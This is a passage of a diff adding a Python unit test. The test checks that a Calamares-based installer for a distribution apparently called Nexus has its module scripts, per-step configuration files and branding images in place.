+        configured = {p.stem for p in (etc / "modules").glob("*.conf")}
+        self.assertLessEqual({"nexusboot", "nexuslogin"}, ours)
+        for module in ours:
+            self.assertTrue((ROOT / "packaging/installer/root/usr/lib/nexus/calamares-modules" / module / "main.py").is_file(), module)
+        no_settings_needed = {"summary", "localecfg", "networkcfg", "hwclock", "initramfscfg"} | ours
+        for step in steps:
+            name = step.split("@")[0]
+            if "@" in step:
+                self.assertIn(f"config:   {name}-{step.split('@')[1]}.conf", text, step)
+                self.assertIn(f"{name}-{step.split('@')[1]}", configured, step)
+            elif name not in no_settings_needed:
+                self.assertIn(name, configured, f"no modules/{name}.conf")
+        self.assertLessEqual(ours, steps)
+        branding = (etc / "branding/nexus/branding.desc").read_text()
+        for image in ("logo.png", "welcome.png", "slide1.png", "slide4.png", "stylesheet.qss", "check.svg"):
+            self.assertTrue((etc / "branding/nexus" / image).is_file(), image)
+        self.assertIn("@VERSION@", branding)
+
+
+if __name__ == "__main__":
+    unittest.main()
